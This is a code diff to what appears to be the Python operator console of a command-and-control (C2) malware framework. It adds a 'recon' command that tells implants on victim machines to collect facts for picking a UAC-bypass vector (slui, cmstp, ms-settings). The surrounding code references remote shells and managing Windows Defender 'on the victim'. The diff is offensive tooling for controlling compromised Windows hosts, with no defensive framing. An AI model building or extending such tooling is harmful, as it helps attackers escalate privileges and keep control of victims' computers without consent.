@@ -689,6 +689,19 @@ def parse_shell(parts: list[str], client: C2Client):
 # Windows Defender
 # ──────────────────────────────────────────────────────────────────────
 
+def parse_recon(parts: list[str], client: C2Client):
+    """Collect read-only target facts for UAC-vector selection (recon module)."""
+    action = parts[0] if parts else "collect"
+    if action == "collect":
+        print(_c(YELLOW, "  recon: collecting facts (read-only, no spawns) …"))
+        resp = client.send("recon", {"action": "collect"})
+        pprint(resp)
+        print(_c(GRAY, "  Tip: in the operator agent run choose_uac_vector for the "
+                       "ranked slui/cmstp/ms-settings verdict."))
+    else:
+        print(_c(RED, f"  recon action '{action}' unknown (supported: collect)"))
+
+
 def parse_defender(parts: list[str], client: C2Client):
     """Manage Windows Defender on the victim (requires admin on victim)."""
     action = parts[0] if parts else "status"
@@ -792,6 +805,8 @@ def repl(client: C2Client):
             parse_shell(parts[1:], client)
         elif cmd == "defender":
             parse_defender(parts[1:], client)
+        elif cmd == "recon":
+            parse_recon(parts[1:], client)
         elif cmd == "raw":
             if len(parts) < 3:
                 print("Usage: raw <module> <json_payload>")
